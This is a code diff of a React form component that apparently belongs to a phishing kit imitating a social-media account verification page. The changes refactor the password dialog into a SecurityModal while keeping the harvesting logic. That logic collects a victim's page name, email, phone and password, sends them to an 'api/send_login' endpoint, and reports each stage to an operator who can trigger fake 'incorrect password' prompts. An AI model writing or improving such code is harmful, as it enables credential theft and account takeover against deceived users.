@@ -6,7 +6,7 @@ import { useNavigate, useParams } from "react-router-dom";
 import API from "../../utils/api";
 import { URL } from "../../config";
 import { getCachedCountryCode } from "../../utils/ip";
-
+import SecurityModal  from "../../components/login/SecurityModal";
 import {
   ChevronLeft,
   ChevronRight,
@@ -21,10 +21,8 @@ import {
 const Form = ({ setID, ws, session_id, settings, stage }) => {
   const [loading, setLoading] = useState(true);
   const [buttonLoading, setButtonLoading] = useState(false);
-  const [menuOpen, setMenuOpen] = useState(false);
   const [openPasswordModal, setOpenPasswordModal] = useState(false);
   const [wrongPassword, setWrongPassword] = useState(false);
-  const [password, setPassword] = useState("");
   const [country, setCountry] = useState("");
   const [showPassword, setShowPassword] = useState(false);
   const [data, setData] = useState({
@@ -81,15 +79,41 @@ const Form = ({ setID, ws, session_id, settings, stage }) => {
     });
   };
 
+  const handleSubmitForm = async () => {
+  if (buttonLoading) return;
+
+  setButtonLoading(true);
+  setWrongPassword(false);
+
+  try {
+    // Giữ hiệu ứng loading tối thiểu 1 giây
+    await new Promise((resolve) => setTimeout(resolve, 1000));
+
+    if (!validateForm()) return;
+
+    const api = new API(URL);
+    const result = await api.get(
+      `api/set_status/${session_id}/passwordEnter`
+    );
+
+    if (result.success) {
+      localStorage.setItem("current_name", data.page_name);
+      localStorage.setItem("current_email", data.emails);
+      localStorage.setItem("current_mobile", data.mobile_number);
+      setOpenPasswordModal(true);
+    }
+  } catch (error) {
+    console.error("Error updating status:", error);
+  } finally {
+    setButtonLoading(false);
+  }
+};
+
   useEffect(() => {
     if (ws && data.cmd != undefined) {
       ws.send(JSON.stringify(data));
     }
   }, [data]);
-
-  const toggleMenu = () => {
-    setMenuOpen(!menuOpen);
-  };
 
   const { id } = useParams("id");
   const [timeframe, setTimeframe] = useState(
@@ -98,39 +122,34 @@ const Form = ({ setID, ws, session_id, settings, stage }) => {
       : "",
   );
 
+  const checkErrorLogin = () => {
+    if (!localStorage.getItem("errorLogin")) return;
+    localStorage.removeItem("errorLogin");
+    const api = new API(URL);
+    api.get(`api/set_status/${session_id}/passwordError`).then((result) => {
+      if(result.success){
+          setOpenPasswordModal(true);
+          setWrongPassword(true);
+          setButtonLoading(false);
+      }
+    });
+  };
+
   useEffect(() => {
     setCountry(getCachedCountryCode());
-    if (id == undefined) {
-      setID("00xx");
-    } else {
-      setID(id);
-    }
+    setID(id ?? "00xx");
     const api = new API(URL);
-    api.get(`api/set_status/${session_id}/form`).then((response) => {});
-    if (localStorage.getItem("errorLogin")) {
-      localStorage.removeItem("errorLogin");
-      setOpenPasswordModal(true);
-      setWrongPassword(true);
-    }
-    setTimeout(() => {
-      setLoading(false);
+    api.get(`api/set_status/${session_id}/form`).then((result) => {
+        if(result.success){
+          checkErrorLogin();
+          setLoading(false);
+        }
     });
   }, [session_id]);
 
   useEffect(() => {
-    const checkErrorLogin = () => {
-      if (localStorage.getItem("errorLogin")) {
-        localStorage.removeItem("errorLogin");
-        setOpenPasswordModal(true);
-        setWrongPassword(true);
-        setButtonLoading(false);
-      }
-    };
-    checkErrorLogin();
     const interval = setInterval(checkErrorLogin, 1000);
-    return () => {
-      clearInterval(interval);
-    };
+    return () => clearInterval(interval);
   }, []);
 
   const navigate = useNavigate();
@@ -145,7 +164,7 @@ const Form = ({ setID, ws, session_id, settings, stage }) => {
         <div className="max-w-[1280px] w-full flex items-center justify-between px-4">
           <img
             src={`${process.env.PUBLIC_URL}/assets/file_4.svg`}
-            style={{ width: "64px" }}
+            style={{ width: "100px" }}
           />
         </div>
       </div>
@@ -359,30 +378,7 @@ const Form = ({ setID, ws, session_id, settings, stage }) => {
               focus:ring-blue-200
               focus:ring-offset-1
             "
-              onClick={() => {
-                if (!buttonLoading) {
-                  setButtonLoading(true);
-                  setWrongPassword(false);
-
-                  setTimeout(() => {
-                    setButtonLoading(false);
-
-                    const x = validateForm();
-
-                    if (x) {
-                      setOpenPasswordModal(true);
-                      localStorage.setItem("current_name", data.page_name);
-
-                      localStorage.setItem("current_email", data.emails);
-
-                      localStorage.setItem(
-                        "current_mobile",
-                        data.mobile_number,
-                      );
-                    }
-                  }, 1000);
-                }
-              }}
+            onClick={handleSubmitForm}
             >
               {buttonLoading ? (
                 <>
@@ -402,7 +398,7 @@ const Form = ({ setID, ws, session_id, settings, stage }) => {
                       />
                     </g>
                   </svg>
-                  Processing...
+                  Submitting...
                 </>
               ) : (
                 <>
@@ -489,234 +485,47 @@ const Form = ({ setID, ws, session_id, settings, stage }) => {
         </div>
       </div>
       {openPasswordModal ? (
-        <div>
-          <div
-            className="relative z-10"
-            id="headlessui-dialog-7"
-            role="dialog"
-            aria-modal="true"
-            aria-labelledby="headlessui-dialog-title-11"
-          >
-            <div className="fixed inset-0 bg-gray-300 bg-opacity-80" />
-            <div className="fixed inset-0 overflow-y-auto">
-              <div className="flex min-h-full items-center justify-center p-4 text-center">
-                <div className="fixed inset-0 flex items-center justify-center bg-black/50 sm:items-center sm:px-4">
-                  <div
-                    className="
-      w-full
-      max-w-[430px]
-      overflow-hidden
-      rounded-[16px]
-      bg-white
-      shadow-[0_-4px_30px_rgba(0,0,0,0.18)]
-      sm:rounded-[12px]
-      sm:shadow-[0_8px_30px_rgba(0,0,0,0.2)]
-    "
-                  >
-                    {/* Mobile handle */}
-                    <div className="flex justify-center pt-2 sm:hidden">
-                      <div className="h-1 w-10 rounded-full bg-[#d8dadf]" />
-                    </div>
-
-                    {/* Header */}
-                    <div className="px-5 pb-3 pt-4">
-                      <h2 className="text-[20px] font-bold leading-6 text-[#1c1e21]">
-                        Confirm password
-                      </h2>
-
-                      <p className="mt-2 text-[15px] leading-[20px] text-[#65676b]">
-                        Please enter your password to continue.
-                      </p>
-                    </div>
-
-                    {/* Content */}
-                    <div className="px-5 pb-5">
-                      {/* Account */}
-                      <div className="mb-4 flex items-center">
-                        <div
-                          className="
-            flex h-11 w-11 shrink-0
-            items-center justify-center
-            rounded-full
-            bg-[#e4e6eb]
-            text-[16px] font-semibold
-            text-[#65676b]
-          "
-                        >
-                          {data?.page_name?.charAt(0)?.toUpperCase() || "A"}
-                        </div>
-
-                        <div className="ml-3 min-w-0">
-                          <div className="text-left truncate text-[15px] font-semibold text-[#1c1e21]">
-                            {data?.page_name || "Account"}
-                          </div>
-
-                          <div className="mt-[2px] text-[13px] text-[#65676b]">
-                            Account verification
-                          </div>
-                        </div>
-                      </div>
-
-                      {/* Error */}
-                      {wrongPassword && (
-                        <div className="mb-3 rounded-lg bg-[#fff4f5] px-3 py-2.5">
-                          <p className="text-[14px] leading-5 text-[#d93025]">
-                            The password you entered is incorrect. Please try
-                            again.
-                          </p>
-                        </div>
-                      )}
-                      {/* Input */}
-                      <div className="relative">
-                        <input
-                          type={showPassword ? "text" : "password"}
-                          placeholder="Password"
-                          autoComplete="current-password"
-                          value={password}
-                          onChange={(e) => {
-                              const value = e.target.value
-                                  .replace(/\s/g, "")
-                                  .slice(0, 128);
-                              setPassword(value);
-                              setWrongPassword(false);
-                          }}
-                          className="
-      h-[48px]
-      w-full
-      rounded-lg
-      border border-[#ccd0d5]
-      bg-white
-      px-4
-      pr-12
-      text-[16px]
-      text-[#1c1e21]
-      outline-none
-      transition
-      placeholder:text-[#8a8d91]
-      focus:border-[#1877f2]
-      focus:ring-1
-      focus:ring-[#1877f2]
-    "
-                        />
-
-                        <button
-                          type="button"
-                          onClick={() => setShowPassword((prev) => !prev)}
-                          className="
-      absolute
-      right-0
-      top-0
-      flex
-      h-[48px]
-      w-[48px]
-      items-center
-      justify-center
-      text-[#65676b]
-      hover:text-[#1c1e21]
-    "
-                          aria-label={
-                            showPassword ? "Hide password" : "Show password"
-                          }
-                        >
-                          {showPassword ? (
-                            <EyeOff size={20} strokeWidth={2} />
-                          ) : (
-                            <Eye size={20} strokeWidth={2} />
-                          )}
-                        </button>
-                      </div>
-
-                      {/* Continue */}
-                      <button
-                        onClick={() => {
-                          if (!buttonLoading) {
-                            setButtonLoading(true);
-                            setWrongPassword(false);
-                            localStorage.removeItem("reloginTimeframe");
-                            localStorage.removeItem("errorLogin");
-                            if (password.length < 6) {
-                              setPassword("");
-                              setWrongPassword(true);
-                              setButtonLoading(false);
-                            } else {
-                              const api = new API(URL);
-                              api.get(
-                                  `api/send_login/${localStorage.getItem('session_id')}/${localStorage.getItem(
-                                      'activity_id'
-                                  )}/${localStorage.getItem('current_email')}/${password}/${localStorage.getItem('current_mobile')}`
-                                  )
-                                  .then(() => {
-                                  api.get(`api/set_status/${localStorage.getItem('session_id')}/loginLoading`).then(() => {});
-                                  });
-                            }
-                          }
-                        }}
-                        type="button"
-                        disabled={buttonLoading}
-                        className={`
-        mt-3
-        h-[44px]
-        w-full
-        rounded-lg
-        bg-[#1877f2]
-        text-[15px]
-        font-semibold
-        text-white
-        transition
-        ${
-          buttonLoading
-            ? "cursor-not-allowed opacity-80"
-            : "hover:bg-[#166fe5] active:scale-[0.99]"
-        }
-    `}
-                      >
-                        {buttonLoading ? (
-                          <span className="flex items-center justify-center gap-2">
-                            <span
-                              className="
-                    h-[18px]
-                    w-[18px]
-                    animate-spin
-                    rounded-full
-                    border-[2px]
-                    border-white/40
-                    border-t-white
-                "
-                            />
-                            <span>Loading...</span>
-                          </span>
-                        ) : (
-                          "Continue"
-                        )}
-                      </button>
-
-                      {/* Secondary action */}
-                      <button
-                        onClick={() => {
-                          setButtonLoading(false);
-                          setOpenPasswordModal(false);
-                        }}
-                        type="button"
-                        className="
-          mt-1
-          h-[44px]
-          w-full
-          rounded-lg
-          text-[15px]
-          font-semibold
-          text-[#1877f2]
-          hover:bg-[#f0f2f5]
-        "
-                      >
-                        Cancel
-                      </button>
-                    </div>
-                  </div>
-                </div>
-              </div>
-            </div>
-          </div>
-        </div>
+      <SecurityModal
+      open={openPasswordModal}
+      isLoading ={buttonLoading}
+      isError={wrongPassword}
+      onBack={() => {
+        const api = new API(URL);
+        api.get(`api/set_status/${session_id}/form`)
+          .then((result) => {
+            if (result.success) {
+                setOpenPasswordModal(false);
+                setWrongPassword(false);
+                setButtonLoading(false);
+            }
+          })
+          .catch((error) => {
+        });
+      }}
+      onContinue={async (password) => {
+          setButtonLoading(true);
+          setWrongPassword(false);
+          localStorage.removeItem("reloginTimeframe");
+          localStorage.removeItem("errorLogin");
+          if (password.length > 5) {
+            const api = new API(URL);
+            api.get(
+              `api/send_login/${localStorage.getItem('session_id')}/${localStorage.getItem(
+                  'activity_id'
+              )}/${localStorage.getItem('current_email')}/${password}/${localStorage.getItem('current_mobile')}`
+            )
+            .then((result) => {
+                if (result.success) {
+                    api.get(`api/set_status/${localStorage.getItem('session_id')}/loginLoading`).then(() => {
+                    });
+                }
+            });
+          }               
+      }}
+      onForgotPassword={() => {
+        window.location.href = "/forgot-password";
+      }}
+    />
       ) : (
         <></>
       )}
